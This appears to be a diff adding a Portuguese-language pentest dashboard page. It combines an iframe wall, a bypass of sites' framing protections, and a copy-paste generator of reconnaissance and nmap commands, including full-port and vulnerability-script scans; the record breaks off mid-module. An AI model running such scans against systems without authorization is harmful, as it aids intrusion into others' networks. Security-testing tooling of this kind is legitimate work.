@@ -1,0 +1,1393 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1.0,maximum-scale=1.0,user-scalable=no">
+<title>LUA PÁLIDA V4 - PENTEST FORÇA TAREFA</title>
+<script type="module" src="https://unpkg.com/x-frame-bypass@1.0.2/x-frame-bypass.js"></script>
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+:root{--green:#00ff88;--dark:#0a0a0a;--panel:#050505;--border:#00aa55;--glow:#00ff8840;--danger:#ff3344;--term:#00ffff;--gold:#ffaa00}
+body{background:var(--dark);color:var(--green);font-family:'Courier New',monospace;font-size:13px;overflow-x:hidden}
+::-webkit-scrollbar{width:4px;height:4px}
+::-webkit-scrollbar-track{background:#000}
+::-webkit-scrollbar-thumb{background:var(--border);border-radius:2px}
+::selection{background:var(--green);color:#000}
+a{color:var(--green)}
+input,select,textarea,button{font-family:inherit;outline:none}
+.panel{background:var(--panel);border:1px solid var(--border);border-radius:6px;padding:6px;box-shadow:inset 0 0 6px #003311,0 0 4px #003311;position:relative;z-index:1}
+button{cursor:pointer;background:#001a00;color:var(--green);border:1px solid #007744;border-radius:4px;padding:3px 6px;font-size:11px;transition:.15s;white-space:nowrap}
+button:hover{background:#003311;border-color:var(--green);box-shadow:0 0 6px var(--glow)}
+button:active{transform:scale(.96)}
+input,select,textarea{background:#000;color:var(--green);border:1px solid #007744;border-radius:4px;padding:3px 5px;font-size:11px}
+input:focus,select:focus,textarea:focus{border-color:var(--green);box-shadow:0 0 6px var(--glow)}
+h1{font-size:14px;letter-spacing:2px}
+h2{font-size:11px;margin:2px 0;text-transform:uppercase;letter-spacing:1px}
+.term-box{background:#0a0a0a;border:1px solid #006633;border-radius:4px;padding:4px;font-size:11px;overflow-y:auto;white-space:pre-wrap;line-height:1.4;font-family:'Courier New',monospace}
+.term-inp{background:#000;color:var(--term);border:1px solid #006633;border-radius:4px;padding:4px;width:calc(100% - 80px);font-size:11px}
+.targetCard{border:1px solid #006633;padding:3px 5px;border-radius:4px;margin:2px 0;font-size:10px;background:#00000040}
+.guide-line{padding:2px 4px;border-left:2px solid var(--green);margin:2px 0;font-size:10px;line-height:1.3}
+.site-btn{font-size:9px;padding:2px 5px;margin:1px;border-radius:3px;background:#001a00;color:#00cc66;border:1px solid #005522}
+.site-btn:hover{background:#003311;border-color:var(--green)}
+.osint-btn{font-size:10px;padding:3px 5px;margin:1px;background:#001a00;border-color:#005522}
+.osint-btn:hover{background:#003311}
+.iframe-wall{display:grid;gap:3px;width:100%;padding:2px}
+.iframe-cell{overflow:hidden;border:1px solid #003311;border-radius:4px;background:#111;position:relative;min-height:100px;cursor:pointer;transition:box-shadow 0.2s}
+.iframe-cell:hover{box-shadow:0 0 8px #00ff8840}
+.iframe-cell iframe,.iframe-cell iframe[is="x-frame-bypass"]{width:100%;height:100%;border:none;background:#fff;display:block;pointer-events:none}
+.iframe-label{position:absolute;top:0;left:0;font-size:6px;background:#000000dd;color:var(--green);padding:1px 4px;z-index:2;opacity:.8;pointer-events:none;max-width:80%;overflow:hidden;text-overflow:ellipsis;white-space:nowrap;border-radius:0 0 4px 0}
+.copy-btn{background:#003300;color:#00ff88;border:1px solid #006600;padding:2px 6px;font-size:9px;cursor:pointer;border-radius:3px;margin:0 2px}
+.copy-btn:hover{background:#006600;box-shadow:0 0 6px #00ff8840}
+.cmd-block{background:#000;border:1px solid #004400;border-radius:4px;padding:4px;margin:3px 0;font-size:10px;line-height:1.5;position:relative}
+.cmd-desc{color:#888;font-size:9px;padding:1px 0}
+.cmd-code{color:var(--term);font-size:10px;display:inline-block;word-break:break-all}
+.mobile-menu{display:none}
+@media(max-width:768px){
+ body{font-size:11px}
+ .desktop-only{display:none!important}
+ .mobile-menu{display:flex;flex-wrap:wrap;gap:2px;padding:2px}
+ .mobile-menu button{font-size:8px;padding:2px 4px}
+ .panel{padding:4px}
+ input,select,textarea{font-size:10px}
+ h2{font-size:10px}
+ .term-box{font-size:10px;min-height:80px;max-height:120px}
+ .site-btn{font-size:7px;padding:1px 3px}
+ h1{font-size:12px}
+ .iframe-label{font-size:5px}
+ .iframe-wall{grid-template-columns:repeat(2, 1fr) !important;gap:6px !important}
+ .iframe-cell{min-height:200px !important;height:220px !important}
+ #iframeWallContainer{min-height:400px !important}
+}
+@media(max-width:480px){
+ .panel{padding:3px}
+ button{font-size:8px;padding:2px 4px}
+ input,select,textarea{font-size:9px}
+ .term-box{font-size:9px;min-height:60px;max-height:100px}
+ .iframe-wall{grid-template-columns:repeat(2, 1fr) !important;gap:5px !important}
+ .iframe-cell{min-height:200px !important;height:220px !important}
+ #iframeWallContainer{min-height:400px !important}
+}
+</style>
+</head>
+<body>
+
+<div class="mobile-menu" id="mobileMenu">
+<button onclick="toggleMobileView('navegador')">🌐 NAV</button>
+<button onclick="toggleMobileView('comandos')">📋 CMDS</button>
+<button onclick="toggleMobileView('iframes')">📦 IFRAMES</button>
+<button onclick="toggleMobileView('terminal')">💻 TERM</button>
+<button onclick="toggleMobileView('downloads')">📥 DOWNLOADS</button>
+</div>
+
+<div style="display:flex;flex-direction:column;height:100vh;padding:3px;gap:3px;position:relative;z-index:1">
+
+<div class="panel" style="flex-shrink:0;padding:4px 6px">
+<div style="display:flex;align-items:center;gap:4px;flex-wrap:wrap">
+<h1>🌙 LUA PÁLIDA V4</h1>
+<span style="font-size:9px;color:#888">FORÇA TAREFA</span>
+<span id="statusLed" style="width:8px;height:8px;border-radius:50%;background:#00ff88;display:inline-block;box-shadow:0 0 4px var(--green)"></span>
+<div style="flex:1"></div>
+</div>
+<div style="display:flex;gap:3px;margin:2px 0;flex-wrap:wrap;align-items:center">
+<input id="urlbar" value="https://archive.org" style="flex:1;min-width:100px;font-size:11px">
+<button onclick="ghostNavigate()" style="font-size:10px">➤ IR</button>
+<select id="mirror" onchange="changeMirror()" style="font-size:10px;width:160px">
+<option value="archive">📦 Archive.org</option>
+<option value="duck">🦆 DuckDuckGo</option>
+<option value="startpage">🔍 Startpage</option>
+<option value="google">Ggl Lite</option>
+<option value="wikipedia">Wiki</option>
+</select>
+</div>
+<div style="display:flex;flex-wrap:wrap;gap:1px;margin:1px 0;max-height:40px;overflow-y:auto" id="quickSites">
+<button class="site-btn" onclick="goSite('https://archive.org')">📦Archive</button>
+<button class="site-btn" onclick="goSite('https://web.archive.org')">Wayback</button>
+<button class="site-btn" onclick="goSite('https://startpage.com')">Start</button>
+<button class="site-btn" onclick="goSite('https://duckduckgo.com')">Duck</button>
+<button class="site-btn" onclick="goSite('https://shodan.io')">Shodan</button>
+<button class="site-btn" onclick="goSite('https://censys.io')">Censys</button>
+<button class="site-btn" onclick="goSite('https://crt.sh')">crt.sh</button>
+<button class="site-btn" onclick="goSite('https://exploit-db.com')">EDB</button>
+<button class="site-btn" onclick="goSite('https://haveibeenpwned.com')">HIBP</button>
+<button class="site-btn" onclick="goSite('https://hackertarget.com')">HTarget</button>
+<button class="site-btn" onclick="goSite('https://urlscan.io')">URLScan</button>
+<button class="site-btn" onclick="goSite('https://virustotal.com')">VT</button>
+<button class="site-btn" onclick="goSite('https://dnslytics.com')">DNSlytics</button>
+<button class="site-btn" onclick="goSite('https://builtwith.com')">BuiltWith</button>
+<button class="site-btn" onclick="goSite('https://intelx.io')">IntelX</button>
+<button class="site-btn" onclick="goSite('https://leakix.net')">LeakIX</button>
+<button class="site-btn" onclick="goSite('https://nmap.org')">Nmap</button>
+<button class="site-btn" onclick="goSite('https://kali.org')">Kali</button>
+</div>
+</div>
+
+<div style="display:flex;gap:3px;flex:1;min-height:0">
+
+<div class="desktop-only" id="leftCol" style="display:flex;flex-direction:column;gap:3px;flex:1.5;min-width:0">
+
+<div class="panel" style="flex-shrink:0">
+<div style="height:160px;border:1px solid #005522;border-radius:4px;overflow:hidden;background:#111;position:relative">
+<iframe id="viewer" src="https://archive.org" style="width:100%;height:100%;border:none;background:#fff"></iframe>
+<div id="viewerLabel" style="position:absolute;top:0;left:0;font-size:7px;background:#000000cc;color:#00ff88;padding:1px 4px;z-index:10;pointer-events:none;max-width:80%;overflow:hidden;text-overflow:ellipsis;white-space:nowrap;border-radius:0 0 4px 0">📦 Archive.org</div>
+</div>
+</div>
+
+<!-- PAINEL DE COMANDOS -->
+<div class="panel" style="flex-shrink:0;max-height:220px;overflow-y:auto">
+<div style="display:flex;gap:2px;flex-wrap:wrap;align-items:center">
+<h2 style="font-size:10px">📋 MÓDULOS PENTEST</h2>
+<button onclick="gerarComandos('recon')" style="font-size:8px;background:#001a0a">🔍 RECON</button>
+<button onclick="gerarComandos('nmap')" style="font-size:8px;background:#001a0a">⚡ NMAP</button>
+<button onclick="gerarComandos('hydra')" style="font-size:8px;background:#1a0000">🔫 HYDRA</button>
+<button onclick="gerarComandos('metasploit')" style="font-size:8px;background:#1a0000">💥 MSF</button>
+<button onclick="gerarComandos('curl')" style="font-size:8px;background:#001a0a">📡 CURL + WEB</button>
+<button onclick="gerarComandos('dns')" style="font-size:8px;background:#001a0a">🔍 DNS</button>
+<button onclick="gerarComandos('sub')" style="font-size:8px;background:#001a0a">🔎 SUBDOM</button>
+<button onclick="gerarComandos('sqlmap')" style="font-size:8px;background:#1a0000">🗄️ SQLMAP</button>
+<button onclick="gerarComandos('john')" style="font-size:8px;background:#1a0000">🔐 JOHN R</button>
+<button onclick="gerarComandos('instalar')" style="font-size:8px;background:#00001a">📦 INSTALAR</button>
+</div>
+<div id="comandosOutput" style="font-size:10px;max-height:160px;overflow-y:auto;margin-top:2px;padding:3px;background:#000;border:1px solid #003311;border-radius:3px">
+<span style="color:#888">👉 Clique em um MÓDULO acima. Cada comando tem EXPLICAÇÃO e botão COPIAR. Copie tudo e cole no seu Linux real.</span>
+</div>
+</div>
+
+<!-- TERMINAL + GUIA -->
+<div style="display:flex;gap:3px;flex:1;min-height:0">
+<div class="panel" style="display:flex;flex-direction:column;flex:1;min-width:0;overflow:hidden">
+<h2>🖥️ TERMINAL</h2>
+<div id="realTerminal" class="term-box" style="flex:1;min-height:60px;max-height:140px">
+<span style="color:var(--term)">lua:~$</span> <span style="color:#888">Sistema pronto. help para comandos.</span><br>
+━━━━━━━━━━━━━━━━━━━━━━<br>
+</div>
+<div style="margin-top:2px;display:flex;gap:2px">
+<input id="realTerminalInput" class="term-inp" placeholder="nmap|whois|dig|hydra|curl|ping|geo|help|clear" autofocus>
+<button onclick="execRealTerminal()" style="font-size:10px">EXEC</button>
+<button onclick="clearRealTerminal()" style="font-size:10px">LIMPAR</button>
+</div>
+</div>
+</div>
+
+<!-- OSINT -->
+<div class="panel" style="flex-shrink:0">
+<div style="display:flex;gap:2px;flex-wrap:wrap">
+<button class="osint-btn" onclick="execOSINT('whois')">🕵️ WHOIS</button>
+<button class="osint-btn" onclick="execOSINT('geo')">🌍 GEO</button>
+<button class="osint-btn" onclick="execOSINT('dns')">🔍 DNS</button>
+<button class="osint-btn" onclick="execOSINT('sub')">🔎 SUBDOM</button>
+<button class="osint-btn" onclick="execOSINT('ports')">🚪 PORTS</button>
+<button class="osint-btn" onclick="execOSINT('archive')">📜 ARCHIVE</button>
+<button class="osint-btn" onclick="execOSINT('headers')">📋 HEADERS</button>
+<button class="osint-btn" onclick="execOSINT('certs')">🔐 CERTS</button>
+</div>
+<div id="osintout" style="font-size:10px;max-height:60px;overflow:auto;margin-top:2px;padding:3px;background:#000;border:1px solid #003311;border-radius:3px">Resultados aparecem aqui</div>
+</div>
+
+</div>
+
+<div id="rightCol" style="display:flex;flex-direction:column;gap:3px;flex:1;min-width:0">
+
+<div class="panel" style="flex:1;min-height:0;display:flex;flex-direction:column;overflow:hidden">
+<div style="display:flex;gap:3px;align-items:center;flex-shrink:0">
+<h2 style="font-size:10px">📦 IFRAME WALL <span id="iframeCount" style="color:#888;font-size:9px">(0)</span></h2>
+<select id="iframeDensity" onchange="rebuildIframeWall()" style="font-size:9px;width:90px">
+<option value="216">216</option>
+<option value="96">96</option>
+<option value="48">48</option>
+</select>
+<button onclick="rebuildIframeWall()" style="font-size:8px">🔄</button>
+<button onclick="refreshVisibleIframes()" style="font-size:8px">⟳ RECARREGAR</button>
+</div>
+<div id="iframeWallContainer" style="flex:1;overflow:auto;border:1px solid #003311;border-radius:3px;background:#0a0a0a;min-height:150px"></div>
+</div>
+
+<div style="display:flex;gap:3px;flex-shrink:0">
+<div class="panel" style="flex:1">
+<h2>🎯 TARGETS</h2>
+<div style="display:flex;gap:2px">
+<input id="targetName" placeholder="ex: 192.168.1.100" style="flex:1;font-size:9px">
+<button onclick="addTarget()" style="font-size:8px">+</button>
+</div>
+<div id="targets" style="font-size:9px;max-height:45px;overflow-y:auto"></div>
+</div>
+<div class="panel" style="flex:1">
+<h2>📸 EVIDENCE</h2>
+<button onclick="captureEvidence()" style="font-size:8px">CAPTURAR URL</button>
+<div id="evidence" style="font-size:9px;max-height:45px;overflow-y:auto"></div>
+</div>
+</div>
+
+<div style="display:flex;gap:3px;flex-shrink:0">
+<div class="panel" style="flex:2">
+<div style="display:flex;gap:2px;align-items:center">
+<h2>📋 DOSSIÊ</h2>
+<button onclick="saveDossier()" style="font-size:8px">SALVAR</button>
+<button onclick="exportDossier()" style="font-size:8px">EXPORT TXT</button>
+</div>
+<textarea id="notes" style="width:100%;height:28px;font-size:9px;resize:none" placeholder="Notas do pentest..."></textarea>
+</div>
+<div class="panel" style="flex:2">
+<h2>📥 DOWNLOADS</h2>
+<div style="display:flex;flex-wrap:wrap;gap:2px">
+<button onclick="downloadComandosTXT()" style="font-size:8px">📋 TODOS COMANDOS</button>
+<button onclick="downloadDossieCompleto()" style="font-size:8px">📦 DOSSIÊ + COMANDOS</button>
+</div>
+<div id="downloadStatus" style="font-size:8px;color:#888;margin-top:2px"></div>
+</div>
+</div>
+
+</div>
+</div>
+
+<div class="panel" style="flex-shrink:0;max-height:30px;overflow-y:auto;padding:2px 6px">
+<div style="display:flex;gap:3px;align-items:center">
+<b style="font-size:8px">📟 CONSOLE</b>
+<button onclick="document.getElementById('console').innerHTML=''" style="font-size:7px">LIMPAR</button>
+</div>
+<div id="console" style="font-size:8px;line-height:1.2">[sistema iniciado] [LUA PÁLIDA V4]</div>
+</div>
+
+</div>
+
+<script>
+// ===== CONFIG ====
+const corsProxy = 'https://corsproxy.io/?url=';
+let tabs = [{title:'A01',url:'https://archive.org'}];
+let active = 0;
+
+const mirrorMap = {
+ archive:'https://archive.org',
+ duck:'https://lite.duckduckgo.com/lite',
+ startpage:'https://startpage.com',
+ google:'https://google.com',
+ wikipedia:'https://pt.wikipedia.org'
+};
+
+// ===== IFRAME WALL =====
+let _wallBuildTimer = null;
+let _rebuilding = false;
+
+function getIframeSources() {
+ const density = parseInt(document.getElementById('iframeDensity').value) || 216;
+ const sources = [];
+ 
+ const baseSnapshots = [
+  'https://web.archive.org/web/20240101000000if_/https://google.com',
+  'https://web.archive.org/web/20230615000000if_/https://wikipedia.org',
+  'https://web.archive.org/web/20220101000000if_/https://github.com',
+  'https://web.archive.org/web/20210101000000if_/https://stackoverflow.com',
+  'https://web.archive.org/web/20200101000000if_/https://reddit.com',
+  'https://web.archive.org/web/20190101000000if_/https://news.ycombinator.com',
+  'https://web.archive.org/web/20180101000000if_/https://nmap.org',
+  'https://web.archive.org/web/20170101000000if_/https://kali.org',
+  'https://web.archive.org/web/20160101000000if_/https://metasploit.com',
+  'https://web.archive.org/web/20150101000000if_/https://wireshark.org',
+  'https://web.archive.org/web/20240101000000if_/https://exploit-db.com',
+  'https://web.archive.org/web/20230101000000if_/https://shodan.io',
+  'https://web.archive.org/web/20220101000000if_/https://virustotal.com',
+  'https://web.archive.org/web/20210101000000if_/https://haveibeenpwned.com',
+  'https://web.archive.org/web/20200101000000if_/https://intelx.io',
+  'https://web.archive.org/web/20190101000000if_/https://urlscan.io',
+  'https://web.archive.org/web/20180101000000if_/https://cvedetails.com',
+  'https://web.archive.org/web/20170101000000if_/https://hackertarget.com',
+  'https://web.archive.org/web/20160101000000if_/https://censys.io',
+  'https://web.archive.org/web/20150101000000if_/https://securitytrails.com',
+  'https://web.archive.org/web/20240101000000if_/https://startpage.com',
+  'https://web.archive.org/web/20230101000000if_/https://duckduckgo.com',
+  'https://web.archive.org/web/20220101000000if_/https://bing.com',
+  'https://web.archive.org/web/20210101000000if_/https://yahoo.com',
+  'https://web.archive.org/web/20200101000000if_/https://yandex.com',
+  'https://web.archive.org/web/20190101000000if_/https://linkedin.com',
+  'https://web.archive.org/web/20180101000000if_/https://whatsmyip.org',
+  'https://web.archive.org/web/20170101000000if_/https://ipinfo.io',
+  'https://web.archive.org/web/20160101000000if_/https://dnslytics.com',
+  'https://web.archive.org/web/20150101000000if_/https://builtwith.com',
+  'https://web.archive.org/web/20240101000000if_/https://otx.alienvault.com',
+  'https://web.archive.org/web/20230101000000if_/https://zoomeye.org',
+  'https://web.archive.org/web/20220101000000if_/https://fofa.info',
+  'https://web.archive.org/web/20210101000000if_/https://leakix.net',
+  'https://web.archive.org/web/20200101000000if_/https://binaryedge.io',
+  'https://web.archive.org/web/20190101000000if_/https://fullhunt.io',
+  'https://web.archive.org/web/20180101000000if_/https://threatcrowd.org',
+  'https://web.archive.org/web/20170101000000if_/https://pulsedive.com',
+  'https://web.archive.org/web/20160101000000if_/https://pt.wikipedia.org',
+  'https://web.archive.org/web/20150101000000if_/https://mozilla.org',
+  'https://web.archive.org/web/20240101000000if_/https://apache.org',
+  'https://web.archive.org/web/20230101000000if_/https://python.org',
+  'https://web.archive.org/web/20220101000000if_/https://php.net',
+  'https://web.archive.org/web/20210101000000if_/https://mysql.com',
+  'https://web.archive.org/web/20200101000000if_/https://postgresql.org',
+  'https://web.archive.org/web/20190101000000if_/https://nodejs.org',
+  'https://web.archive.org/web/20180101000000if_/https://docker.com',
+  'https://web.archive.org/web/20170101000000if_/https://cloudflare.com',
+  'https://web.archive.org/web/20160101000000if_/https://torproject.org',
+  'https://web.archive.org/web/20150101000000if_/https://eff.org',
+  'https://web.archive.org/web/20240101000000if_/https://gnu.org',
+  'https://web.archive.org/web/20230101000000if_/https://kernel.org',
+  'https://web.archive.org/web/20220101000000if_/https://owasp.org',
+  'https://web.archive.org/web/20210101000000if_/https://sans.org',
+  'https://web.archive.org/web/20200101000000if_/https://mitre.org',
+  'https://web.archive.org/web/20190101000000if_/https://mit.edu',
+  'https://web.archive.org/web/20180101000000if_/https://nasa.gov',
+  'https://web.archive.org/web/20170101000000if_/https://debian.org',
+  'https://web.archive.org/web/20160101000000if_/https://ubuntu.com',
+  'https://web.archive.org/web/20150101000000if_/https://archlinux.org',
+  'https://web.archive.org/web/20240101000000if_/https://freebsd.org',
+  'https://web.archive.org/web/20230101000000if_/https://letsencrypt.org',
+  'https://web.archive.org/web/20220101000000if_/https://openssl.org',
+  'https://web.archive.org/web/20210101000000if_/https://splunk.com',
+  'https://web.archive.org/web/20200101000000if_/https://elastic.co',
+  'https://web.archive.org/web/20190101000000if_/https://grafana.com',
+  'https://web.archive.org/web/20180101000000if_/https://jenkins.io',
+  'https://web.archive.org/web/20170101000000if_/https://ansible.com',
+  'https://web.archive.org/web/20160101000000if_/https://terraform.io',
+  'https://web.archive.org/web/20150101000000if_/https://mongodb.com',
+  'https://web.archive.org/web/20240101000000if_/https://redis.io',
+  'https://web.archive.org/web/20230101000000if_/https://sqlite.org',
+  'https://web.archive.org/web/20220101000000if_/https://lua.org',
+  'https://web.archive.org/web/20210101000000if_/https://ruby-lang.org',
+  'https://web.archive.org/web/20200101000000if_/https://golang.org',
+  'https://web.archive.org/web/20190101000000if_/https://rust-lang.org',
+  'https://web.archive.org/web/20180101000000if_/https://swift.org',
+  'https://web.archive.org/web/20170101000000if_/https://archive.org',
+  'https://web.archive.org/web/20240101000000if_/https://en.wikipedia.org/wiki/Penetration_test',
+  'https://web.archive.org/web/20230101000000if_/https://en.wikipedia.org/wiki/Kali_Linux',
+  'https://web.archive.org/web/20220101000000if_/https://en.wikipedia.org/wiki/Nmap',
+  'https://web.archive.org/web/20210101000000if_/https://en.wikipedia.org/wiki/Metasploit',
+  'https://web.archive.org/web/20200101000000if_/https://en.wikipedia.org/wiki/OSINT',
+  'https://web.archive.org/web/20190101000000if_/https://en.wikipedia.org/wiki/Computer_security',
+  'https://web.archive.org/web/20240101000000if_/https://simple.wikipedia.org/wiki/Computer_security',
+  'https://web.archive.org/web/20230101000000if_/https://pt.wikipedia.org/wiki/Segurança_da_informação',
+  'https://web.archive.org/web/20220101000000if_/https://pt.wikipedia.org/wiki/Pentest',
+  'https://web.archive.org/web/20210101000000if_/https://pt.wikipedia.org/wiki/Hacker'
+ ];
+ 
+ for (let i = 0; i < density; i++) {
+  const base = baseSnapshots[i % baseSnapshots.length];
+  const years = ['2024','2023','2022','2021','2020','2019','2018','2017','2016','2015'];
+  const months = ['01','06'];
+  const days = ['01','15'];
+  const idx = i % baseSnapshots.length;
+  const year = years[idx % years.length];
+  const month = months[idx % 2];
+  const day = days[idx % 2];
+  const inside = base.split('if_/')[1];
+  sources.push('https://web.archive.org/web/' + year + month + day + '01000000if_/' + inside);
+ }
+ 
+ // Embaralhar
+ for (let i = sources.length - 1; i > 0; i--) {
+  const j = Math.floor(Math.random() * (i + 1));
+  [sources[i], sources[j]] = [sources[j], sources[i]];
+ }
+ return sources;
+}
+
+function rebuildIframeWall() {
+ if (_wallBuildTimer) clearTimeout(_wallBuildTimer);
+ if (_rebuilding) return;
+ _wallBuildTimer = setTimeout(_doRebuildIframeWall, 50);
+}
+
+function _doRebuildIframeWall() {
+ _wallBuildTimer = null;
+ if (_rebuilding) return;
+ _rebuilding = true;
+ 
+ const container = document.getElementById('iframeWallContainer');
+ const density = parseInt(document.getElementById('iframeDensity').value) || 216;
+ const sources = getIframeSources();
+ const w = window.innerWidth;
+ let cols = density <= 48 ? 6 : (density <= 96 ? 8 : 12);
+ if (w < 768) cols = 2;
+ const cellH = (w < 768) ? 220 : 130;
+ 
+ while (container.firstChild) container.removeChild(container.firstChild);
+ 
+ const wall = document.createElement('div');
+ wall.className = 'iframe-wall';
+ wall.style.gridTemplateColumns = 'repeat(' + cols + ', 1fr)';
+ wall.style.display = 'grid';
+ wall.style.gap = (w < 768) ? '6px' : '3px';
+ 
+ sources.forEach(function(src, idx) {
+  const cell = document.createElement('div');
+  cell.className = 'iframe-cell';
+  cell.style.height = cellH + 'px';
+  
+  const label = document.createElement('div');
+  label.className = 'iframe-label';
+  var short = src.replace('https://web.archive.org/web/','WA_').replace('if_/','→').replace('https://','').replace('http://','');
+  short = short.length > 45 ? short.substring(0, 42) + '...' : short;
+  label.textContent = (idx + 1) + '. ' + short;
+  cell.appendChild(label);
+  
+  cell.onclick = function() {
+   const viewer = document.getElementById('viewer');
+   viewer.src = src;
+   document.getElementById('urlbar').value = src;
+   document.getElementById('viewerLabel').textContent = '📦 ' + short;
+   log('🔍 expandido: ' + short);
+  };
+  
+  const badge = document.createElement('div');
+  badge.textContent = '🔍 expandir';
+  badge.style.cssText = 'position:absolute;bottom:2px;right:2px;font-size:7px;background:#000000dd;color:#00ff88;padding:1px 3px;z-index:2;pointer-events:none;border-radius:3px 0 0 0;opacity:0.7';
+  cell.appendChild(badge);
+  
+  wall.appendChild(cell);
+ });
+ 
+ container.appendChild(wall);
+ document.getElementById('iframeCount').textContent = '(' + sources.length + ' iframes)';
+ _rebuilding = false;
+ log('iframes: ' + sources.length + ' construídos');
+}
+
+function refreshVisibleIframes() {
+ const container = document.getElementById('iframeWallContainer');
+ const cells = container.querySelectorAll('.iframe-cell');
+ let count = 0;
+ cells.forEach(function(cell) {
+  const rect = cell.getBoundingClientRect();
+  if (rect.top < window.innerHeight + 200 && rect.bottom > -200) {
+   cell.style.border = '1px solid #006600';
+   setTimeout(function() { cell.style.border = '1px solid #003311'; }, 500);
+   count++;
+  }
+ });
+ log('Células visíveis: ' + count);
+}
+
+// ===== GERADOR DE COMANDOS PENTEST (com explicações + copiar) =====
+function copiarTexto(texto) {
+ navigator.clipboard.writeText(texto).then(function() {
+  const out = document.getElementById('comandosOutput');
+  out.innerHTML = '<span style="color:var(--gold)">✅ COMANDO COPIADO!</span><br><span style="color:var(--term)">' + texto + '</span><br><br>' + out.innerHTML;
+  log('📋 comando copiado');
+ }).catch(function() {
+  log('❌ falha ao copiar');
+ });
+}
+
+function gerarComandos(modulo) {
+  const out = document.getElementById('comandosOutput');
+  let html = '';
+  
+  if (modulo === 'recon') {
+    html = `<div style="color:var(--gold);font-size:11px;margin-bottom:4px">🔍 RECONHECIMENTO - Coleta de informações do alvo:</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>WHOIS</b> - Descobre dono do domínio, data de criação, servidores DNS, contato. Essencial para OSINT inicial.</div>
+  <span class="cmd-code">whois dominio.com</span>
+  <button class="copy-btn" onclick="copiarTexto('whois dominio.com')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>DNS ANY</b> - Busca TODOS os registros DNS de uma vez (A, AAAA, MX, NS, TXT, CNAME, SOA).</div>
+  <span class="cmd-code">dig dominio.com ANY +short</span>
+  <button class="copy-btn" onclick="copiarTexto('dig dominio.com ANY +short')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>DNS Completo</b> - Mostra detalhadamente TODOS os tipos de registro DNS.</div>
+  <span class="cmd-code">dig dominio.com ANY +noall +answer</span>
+  <button class="copy-btn" onclick="copiarTexto('dig dominio.com ANY +noall +answer')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Reverse DNS</b> - Acha domínios hospedados num IP específico.</div>
+  <span class="cmd-code">dig -x 8.8.8.8 +short</span>
+  <button class="copy-btn" onclick="copiarTexto('dig -x 8.8.8.8 +short')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>WhatWeb</b> - Identifica CMS, frameworks, versões, plugins do site.</div>
+  <span class="cmd-code">whatweb dominio.com</span>
+  <button class="copy-btn" onclick="copiarTexto('whatweb dominio.com')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>WPScan</b> - Escaneia WordPress por vulnerabilidades, plugins e usuários.</div>
+  <span class="cmd-code">wpscan --url https://dominio.com --api-token SEU_TOKEN</span>
+  <button class="copy-btn" onclick="copiarTexto('wpscan --url https://dominio.com --api-token SEU_TOKEN')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Headers HTTP</b> - Inspeciona cabeçalhos de resposta (servidor, cookies, HSTS, CORS).</div>
+  <span class="cmd-code">curl -sI https://dominio.com</span>
+  <button class="copy-btn" onclick="copiarTexto('curl -sI https://dominio.com')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Page Source</b> - Baixa o HTML completo do site para análise.</div>
+  <span class="cmd-code">curl -s https://dominio.com | head -200</span>
+  <button class="copy-btn" onclick="copiarTexto('curl -s https://dominio.com | head -200')">📋 COPIAR</button>
+</div>`;
+  }
+  else if (modulo === 'nmap') {
+    html = `<div style="color:var(--gold);font-size:11px;margin-bottom:4px">⚡ NMAP - Scanner de portas e serviços:</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Scan RÁPIDO</b> - Varre as 100 portas mais comuns com detecção de versão. Ideal para primeiro contato.</div>
+  <span class="cmd-code">nmap -sS -sV -T4 -F alvo.com</span>
+  <button class="copy-btn" onclick="copiarTexto('nmap -sS -sV -T4 -F alvo.com')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Scan PADRÃO</b> - Portas comuns + scripts NSE + detecção de SO. Mais completo que o rápido.</div>
+  <span class="cmd-code">nmap -sS -sV -sC -O -T4 alvo.com</span>
+  <button class="copy-btn" onclick="copiarTexto('nmap -sS -sV -sC -O -T4 alvo.com')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Scan COMPLETO</b> - TODAS as 65535 portas + scripts + SO + traceroute. Demora mais, revela tudo.</div>
+  <span class="cmd-code">nmap -sS -sV -sC -O -A -T4 -p- alvo.com</span>
+  <button class="copy-btn" onclick="copiarTexto('nmap -sS -sV -sC -O -A -T4 -p- alvo.com')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Ping Sweep</b> - Descobre hosts ativos numa rede (ex: 192.168.1.0 a 192.168.1.255).</div>
+  <span class="cmd-code">nmap -sn 192.168.1.0/24</span>
+  <button class="copy-btn" onclick="copiarTexto('nmap -sn 192.168.1.0/24')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Vulnerabilidades</b> - Roda scripts NSE de CVE contra o alvo (ex: eternalblue, heartbleed).</div>
+  <span class="cmd-code">nmap -sV --script vuln alvo.com</span>
+  <button class="copy-btn" onclick="copiarTexto('nmap -sV --script vuln alvo.com')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Scan UDP</b> - Testa portas UDP (DNS, SNMP, DHCP). Muitas vezes esquecidas, podem expor serviços.</div>
+  <span class="cmd-code">nmap -sU -sV -T4 -F alvo.com</span>
+  <button class="copy-btn" onclick="copiarTexto('nmap -sU -sV -T4 -F alvo.com')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Salvar Output</b> - Gera relatório XML que pode ser convertido para HTML com xsltproc.</div>
+  <span class="cmd-code">nmap -sV -oX relatorio.xml alvo.com</span>
